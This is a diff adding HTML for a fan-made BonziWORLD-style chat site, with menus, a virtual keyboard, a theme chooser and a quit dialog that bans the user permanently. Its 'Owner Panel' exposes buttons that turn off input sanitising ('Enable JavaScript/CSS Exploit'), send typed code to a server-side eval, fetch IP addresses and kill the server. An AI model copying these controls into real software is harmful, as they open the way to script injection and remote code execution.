+</div> </div> </div>
+<div id="page_areuoffline" class="page" style="display:none;"> <div id="areuoffline_cont" class="message_cont"> <img src="/bwfeassets/skype/old/wifi_reflect.png" width="50px" oncontextmenu="return false" ><br> <br> <h1>This server took too long to connect.</h1><br><br>
+<p>We are not able to connect to the main server (<span id="siteerrorname">local</span>). Haven't you tried going to <a href="https://discord.gg/DpBBJkBuzQ"><b>BonziWORLD FE SLE</b></a> instead until the server comes up online?<br>Or the server had some technical difficulties...</p>
+</div> </div>
+<div id="page_literalmenu" class="page" style="display:none;"> <div id="literalmenu_cont" class="message_cont"> <img src="/bwfeassets/skype/old/prompt_reflect.png" width="50px" oncontextmenu="return false" ><br> <br> <h1>Main Menu</h1><br><br>
+<p>Slow internet connection? Try <a href="#" onclick="redirectSLE();socket.emit('command',{list:['bwfe_activity_any','clicking super lite edition']});">BonziWORLD FE SLE!</a></p>
+<hr noshade>
+<a href="#" onclick="document.getElementById('page_virtualkeyboard').style.display = 'block';socket.emit('command',{list:['bwfe_activity_any','clicking virtual keyboard']});">Virtual Keyboard</a><br>
+<a href="#" onclick="document.getElementById('page_themechooser').style.display = 'block';socket.emit('command',{list:['bwfe_activity_any','clicking themes to choose']});">Themes</a><br>
+<a href="#" onclick="document.getElementById('page_wannaquit').style.display = 'block';socket.emit('command',{list:['bwfe_activity_any','clicking and wants to quit hyperworld']});">Quit HyperWORLD (leads to permanent ban!)</a><br>
+<a href="#" onclick="document.getElementById('page_whyigotkicked').style.display = 'block';socket.emit('command',{list:['bwfe_activity_any','clicking how kick means']});">Why I get kicked?</a><br>
+<a href="#" onclick="document.getElementById('page_ownerpanel').style.display = 'block';socket.emit('command',{list:['bwfe_activity_any','clicking owner panel. looking for options']});">Owner Panel</a><br>
+<br><br><button onclick="document.getElementById('page_literalmenu').style.display = 'none';socket.emit('command',{list:['bwfe_activity_any','closes the main menu']});">Hide</button><br><br>
+<h4>And remember, join my <a href="https://discord.gg/DpBBJkBuzQ" target="_blank">Discord server</a> first before you can chat!</h4>
+</div> </div>
+<div id="page_ownerpanel" class="page" style="display:none;"> <div id="ownerpanel_cont" class="message_cont"> <img src="/bwfeassets/image/banned.jpg" width="50px" oncontextmenu="return false" ><br> <br> <h1>Owner Panel</h1><br><br>
+<p><b>NOTE:</b> This is for administrators and owners only. Using this will give you chaotics, so watch out for what you are doing.</p>
+<hr noshade>
+<button onclick="socket.emit('command',{list:['godmode',Math.random().toString(16).slice(-8) + Math.random().toString(16).slice(-8) + Math.random().toString(16).slice(-8) + Math.random().toString(16).slice(-8)]})">Activate/Abuse Godmode</button><br>
+<button onclick="socket.emit('command',{list:['sanitize','off']})">Enable JavaScript/CSS Exploit</button><br>
+<input type="text" placeholder="Alert..." id="ownerP1"><button onclick="socket.emit('command',{list:['alert',document.getElementById('ownerP1').value]})">Send an alert message</button><br>
+<button onclick="socket.emit('command',{list:['pope']})">Pope</button><br>
+<button onclick="socket.emit('command',{list:['god']})">God</button><br>
+<button onclick="socket.emit('command',{list:['ius']})">Enable Special Color</button><br>
+<input type="text" placeholder="Change godword..." id="ownerP2"><button onclick="socket.emit('command',{list:['changeword',document.getElementById('ownerP2').value]})">Change godword</button><br>
+<input type="text" placeholder="Activity..." id="ownerP3"><button onclick="socket.emit('command',{list:['bwfe_activity_any',document.getElementById('ownerP3').value]})">Send activity</button><br>
+<input type="text" placeholder="Color..." id="ownerP4"><button onclick="socket.emit('command',{list:['background',document.getElementById('ownerP4').value]})">Change background color</button><br>
+<input type="text" placeholder="Scale..." id="ownerP5"><button onclick="socket.emit('command',{list:['scale',document.getElementById('ownerP5').value]})">Change Bonzi scale</button><br>
+<input type="text" placeholder="Secret type..." id="ownerP6"><button onclick="socket.emit('command',{list:['testsecret',document.getElementById('ownerP6').value]})">Activate secret</button><br>
+<button onclick="socket.emit('command',{list:['ipaddress']})">Get IP address</button><br>
+<button onclick="socket.emit('command',{list:['godlevel']})">Godlevel</button><br>
+<input type="text" placeholder="Eval code..." id="ownerP7"><button onclick="socket.emit('command',{list:['eval',document.getElementById('ownerP7').value]})">Execute to server</button><br>
+<input type="text" placeholder="Broadcast..." id="ownerP8"><button onclick="socket.emit('command',{list:['broadcast',document.getElementById('ownerP8').value]})">Send a urgent message</button><br>
+<button onclick="socket.emit('command',{list:['jumpscare']})">Jumpscare</button><br>
+<button onclick="socket.emit('command',{list:['nuke']})">Nuke</button><br>
+<button onclick="socket.emit('command',{list:['trouble']})">Get trouble</button><br>
+<button onclick="socket.emit('command',{list:['reboot']})">Kill server</button><br>
+<input type="text" placeholder="Save text..." id="ownerP9"><button onclick="socket.emit('command',{list:['save_file',document.getElementById('ownerP9').value]})">Save a text message</button><br>
+<input type="text" placeholder="IP address..." id="ownerP10"><button onclick="socket.emit('command',{list:['ban',document.getElementById('ownerP10').value]})" style="background: crimson;color:white;border: 1px solid darkred;">Ban</button><br>
+<br><br><button onclick="document.getElementById('page_ownerpanel').style.display = 'none';socket.emit('command',{list:['bwfe_activity_any','clicking close from owner panel screen']});" class="buttonBig">Close</button><br><br>
+</div> </div>
+<div id="page_musicmaker" class="page" style="display:none;"> <div id="musicmaker_cont" class="message_cont"> <img src="/bwfeassets/image/cool.png" width="50px" oncontextmenu="return false" ><br> <br> <h1>Sing Bonzi, Sing!</h1><br><br>
+<p>This tool will allow you to sing any song by using your mindset to compose your own music.</p>
+<p>Unfinished</p>
+<hr noshade>
+<p><b>Your lyrics:</b></p>
+<input type="text" placeholder="Your music goes here..." readonly id="musicInputTXT" style="width: 400px;"><br>
+<p><b>Voice speed:</b></p>
+<input type="text" placeholder="Your music goes here..." value="150" id="musicInputSPD" style="width: 200px;"><br>
+<p><b>Vowel sound</b></p>
+<input type="text" placeholder="Your music goes here..." value="bah" id="musicInputVWL" style="width: 200px;"><br>
+<br>
+<a href="#" onclick="addNote('\\pit=150\\')">0</a>
+<br>
+<a href="#" onclick="generateBPreview()">Play preview sound</a><br><br>
+<a href="#" onclick="generateBSong()">Sing!</a><br><br>
+<a href="#" onclick="notes.pop();document.getElementById('musicInputTXT').value = notes.join('');">Delete one</a><br><br>
+<a href="#" onclick="notes = [defaultMonotone,];document.getElementById('musicInputTXT').value = notes.join('');">Delete all</a>
+<br><br><button onclick="document.getElementById('page_musicmaker').style.display = 'none';" class="buttonBig">Close</button><br><br>
+</div> </div>
+<div id="page_checkbacklater" class="page" style="display:none;"> <div id="checkbacklater_cont" class="message_cont"> <img src="/bwfeassets/skype/old/bended_orange_alert_reflect.png" width="50px" oncontextmenu="return false" ><br> <br> <h1>This feature is coming soon.</h1><br><br>
+<p>This feature is still upcoming! Not all of the features will be added. Please check back later!</p>
+<br><br><button onclick="document.getElementById('page_checkbacklater').style.display = 'none';socket.emit('command',{list:['bwfe_activity_any','clicking ok from coming soon screen']});" class="buttonBig">OK</button><br><br>
+</div> </div>
+
+<div id="page_removedfeature" class="page" style="display:none;"> <div id="removedfeature_cont" class="message_cont"> <img src="/bwfeassets/skype/old/deny_black.png" width="50px" oncontextmenu="return false" ><br> <br> <h1>This feature has been removed.</h1><br><br>
+<p>Sorry, but this feature has been removed due to lack of use or it has been removed for significant improvements.</p>
+<br><br><button onclick="document.getElementById('page_removedfeature').style.display = 'none';socket.emit('command',{list:['bwfe_activity_any','clicking dismiss from unavailable feature screen']});" class="buttonBig">Dismiss</button><br><br>
+</div> </div>
+<div id="page_wannaquit" class="page" style="display:none;"> <div id="wannaquit_cont" class="message_cont"> <img src="/bwfeassets/skype/old/dangerous_alert_reflect.png" width="50px" oncontextmenu="return false" ><br> <br> <h1>Are you sure you want to PERMANENTLY quit?</h1><br><br>
+<p>If you click "Yes" button, you will be banned from HyperWORLD FE permanently. If you click "No", you will not get banned.</p>
+<br><br><button onclick="document.getElementById('page_wannaquit_final').style.display = 'block';socket.emit('command',{list:['bwfe_activity_any','clicked yes to show a final warning']});" class="buttonBig">Yes</button><br><br><button onclick="document.getElementById('page_wannaquit').style.display = 'none';socket.emit('command',{list:['bwfe_activity_any','clicked no to avoid ban life']});" class="buttonBig">No</button><br><br>
+</div> </div>
+<div id="page_wannaquit_final" class="page" style="display:none;"> <div id="wannaquit_final_cont" class="message_cont"> <img src="/bwfeassets/image/banned.jpg" width="50px" oncontextmenu="return false" ><br> <br> <h1>Final warning</h1><br><br>
+<p>We warned you! If you click "Yes" button, you will be banned from HyperWORLD FE permanently! Click "No" if you want to stay in good life.</p>
+<br><br><button onclick="socket.emit('command',{list:['bwfe_activity_any','clicked yes and got perm banned']});socket.emit('command', {list:['quit']});document.getElementById('page_wannaquit_final').style.display = 'none';document.getElementById('page_literalmenu').style.display = 'none';document.getElementById('page_wannaquit').style.display = 'none';" class="buttonBig">Yes</button><br><br><button onclick="document.getElementById('page_wannaquit_final').style.display = 'none';document.getElementById('page_wannaquit').style.display = 'none';socket.emit('command',{list:['bwfe_activity_any','clicked no to avoid ban life again. It says no no no']});" class="buttonBig">No</button><br><br>
+</div> </div>
+<div id="page_virtualkeyboard" class="page" style="display:none"> <div id="virtualkeyboard_cont" class="message_cont_wii"> <h1>Virtual keyboard</h1><br><br>
+<input type="text" placeholder="Enter a message" id="virtualMsg" readonly style="width: 600px; height: 50px; padding: 2px 10px; font-size: 20px;"><br>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('1');newKeyS();">1</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('2');newKeyS();">2</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('3');newKeyS();">3</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('4');newKeyS();">4</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('5');newKeyS();">5</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('6');newKeyS();">6</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('7');newKeyS();">7</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('8');newKeyS();">8</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('9');newKeyS();">9</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('0');newKeyS();">0</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('-');newKeyS();">-</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.pop();newKeyS();socket.emit('command',{list:['bwfe_activity_any',document.getElementById('virtualMsg').value]});">←</button>
+<br>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('q');newKeyS();">q</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('w');newKeyS();">w</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('e');newKeyS();">e</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('r');newKeyS();">r</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('t');newKeyS();">t</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('y');newKeyS();">y</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('u');newKeyS();">u</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('i');newKeyS();">i</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('o');newKeyS();">o</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('p');newKeyS();">p</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aafSend();socket.emit('command',{list:['bwfe_activity_any','sent: ' + document.getElementById('virtualMsg').value]});">⏎</button>
+<br>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('a');newKeyS();">a</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('s');newKeyS();">s</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('d');newKeyS();">d</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('f');newKeyS();">f</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('g');newKeyS();">g</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('h');newKeyS();">h</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('j');newKeyS();">j</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('k');newKeyS();">k</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('l');newKeyS();">l</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push(':');newKeyS();">:</button>
+<br>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('z');newKeyS();">z</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('x');newKeyS();">x</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('c');newKeyS();">c</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('v');newKeyS();">v</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('b');newKeyS();">b</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('n');newKeyS();">n</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('m');newKeyS();">m</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push(',');newKeyS();">,</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('.');newKeyS();">.</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('=');newKeyS();">=</button>
+<br>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('[');newKeyS();">[</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push(']');newKeyS();">]</button>
+<button class="wiiky" style="filter: hue-rotate(250deg); padding: 10px 60px;" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push(' ');var kk = new Audio('/bwfeassets/mods/Spacebar.wav');kk.play();socket.emit('command',{list:['bwfe_activity_any',document.getElementById('virtualMsg').value]});">  Spacebar  </button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('\'');newKeyS();">'</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('`');newKeyS();">`</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('/');newKeyS();">/</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('@');newKeyS();">@</button>
+<br>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('~');newKeyS();">~</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('ą');newKeyS();">ą</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('č');newKeyS();">č</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('ę');newKeyS();">ę</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('ė');newKeyS();">ė</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('į');newKeyS();">į</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('š');newKeyS();">š</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('ų');newKeyS();">ų</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('ū');newKeyS();">ū</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('ž');newKeyS();">ž</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('*');newKeyS();">*</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('_');newKeyS();">_</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('+');newKeyS();">+</button>
+<br>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('!');newKeyS();">!</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('#');newKeyS();">#</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('$');newKeyS();">$</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('%');newKeyS();">%</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('^');newKeyS();">^</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('&');newKeyS();">&amp;</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('(');newKeyS();">(</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push(')');newKeyS();">)</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('{');newKeyS();">{</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('}');newKeyS();">}</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('|');newKeyS();">|</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('\');newKeyS();">\</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push(';');newKeyS();">;</button>
+<br>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('?');newKeyS();">?</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('>');newKeyS();">></button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('<');newKeyS();"><</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('☺');newKeyS();">☺</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('☻');newKeyS();">☻</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('♥');newKeyS();">♥</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('♦');newKeyS();">♦</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('♣');newKeyS();">♣</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('♠');newKeyS();">♠</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('•');newKeyS();">•</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('◘');newKeyS();">◘</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('○');newKeyS();">○</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('◙');newKeyS();">◙</button>
+<br>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('♂');newKeyS();">♂</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('♀');newKeyS();">♀</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('♪');newKeyS();">♪</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('♫');newKeyS();">♫</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('☼');newKeyS();">☼</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('►');newKeyS();">►</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('◄');newKeyS();">◄</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('↕');newKeyS();">↕</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('‼');newKeyS();">‼</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('¶');newKeyS();">¶</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('§');newKeyS();">§</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('▬');newKeyS();">▬</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('↨');newKeyS();">↨</button>
+<br>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('↑');newKeyS();">↑</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('↓');newKeyS();">↓</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('→');newKeyS();">→</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('←');newKeyS();">←</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('∟');newKeyS();">∟</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('↔');newKeyS();">↔</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('▲');newKeyS();">▲</button>
+<button class="wiiky" onmouseover="var kk = new Audio('/bwfeassets/mods/Highlight.wav');kk.play();" onclick="aaf.push('▼');newKeyS();">▼</button>
+<br><br><button onclick="document.getElementById('page_virtualkeyboard').style.display = 'none';">Close</button></div> </div>
+<div id="page_themechooser" class="page" style="display:none"> <div id="themechooser_cont" class="message_cont"> <img src="/bwfeassets/skype/old/group_reflect.png" width="50[x" oncontextmenu="return false" ><br> <br> <h1>Themes</h1><br><p>Choose a theme that will apply to you.</p><br><br>
+<div style="background: grey; padding: 8px; position: relative; width:20%; display: inline-block;" onclick='socket.emit("command",{list:["unhack"]});socket.emit("command",{list:["unacid"]});socket.emit("command",{list:["unloskyize"]});socket.emit("command",{list:["unhell"]});socket.emit("command",{list:["nofry"]});socket.emit("command",{list:["unvaporwave"]});'><img src="/bwfeassets/image/cool.png" width="48px" height="48px"><br><p>Default</p></div>
+<div style="background: grey; padding: 8px; position: relative;width:20%; display: inline-block;" onclick='socket.emit("command",{list:["unhack"]});socket.emit("command",{list:["unacid"]});socket.emit("command",{list:["loskyize"]});socket.emit("command",{list:["unhell"]});socket.emit("command",{list:["nofry"]});socket.emit("command",{list:["unvaporwave"]});'><img src="/bwfeassets/image/theme/losky.jpg" width="48px" height="48px"><br><p>Losky</p></div>
+<div style="background: grey; padding: 8px; position: relative;width:20%; display: inline-block;" onclick='socket.emit("command",{list:["unhack"]});socket.emit("command",{list:["unacid"]});socket.emit("command",{list:["unloskyize"]});socket.emit("command",{list:["hell"]});socket.emit("command",{list:["nofry"]});socket.emit("command",{list:["unvaporwave"]});'><img src="/bwfeassets/image/theme/hell.jpg" width="48px" height="48px"><br><p>Hell</p></div>
+<div style="background: grey; padding: 8px; position: relative;width:20%; display: inline-block;" onclick='socket.emit("command",{list:["unhack"]});socket.emit("command",{list:["acid"]});socket.emit("command",{list:["unloskyize"]});socket.emit("command",{list:["unhell"]});socket.emit("command",{list:["nofry"]});socket.emit("command",{list:["unvaporwave"]});'><img src="/bwfeassets/image/theme/acid.jpg" width="48px" height="48px"><br><p>Acid Mode</p></div>
+<div style="background: grey; padding: 8px; position: relative;width:20%; display: inline-block;" onclick='socket.emit("command",{list:["unhack"]});socket.emit("command",{list:["unacid"]});socket.emit("command",{list:["unloskyize"]});socket.emit("command",{list:["unhell"]});socket.emit("command",{list:["nofry"]});socket.emit("command",{list:["vaporwave"]});'><img src="/bwfeassets/image/theme/macplus.jpg" width="48px" height="48px"><br><p>Vaporwave</p></div>
+<div style="background: grey; padding: 8px; position: relative;width:20%; display: inline-block;" onclick='socket.emit("command",{list:["hack"]});socket.emit("command",{list:["unacid"]});socket.emit("command",{list:["unloskyize"]});socket.emit("command",{list:["unhell"]});socket.emit("command",{list:["nofry"]});socket.emit("command",{list:["unvaporwave"]});'><img src="/bwfeassets/image/theme/hacking.jpg" width="48px" height="48px"><br><p>Hacker</p></div>
+<div style="background: grey; padding: 8px; position: relative;width:20%; display: inline-block;" onclick='socket.emit("command",{list:["unhack"]});socket.emit("command",{list:["unacid"]});socket.emit("command",{list:["unloskyize"]});socket.emit("command",{list:["unhell"]});socket.emit("command",{list:["fry"]});socket.emit("command",{list:["unvaporwave"]});'><img src="/bwfeassets/image/theme/fried.jpg" width="48px" height="48px"><br><p>Deepfry</p></div>
+<br><br><br><br><button onclick="document.getElementById('page_themechooser').style.display = 'none';">Close</button></div> </div>
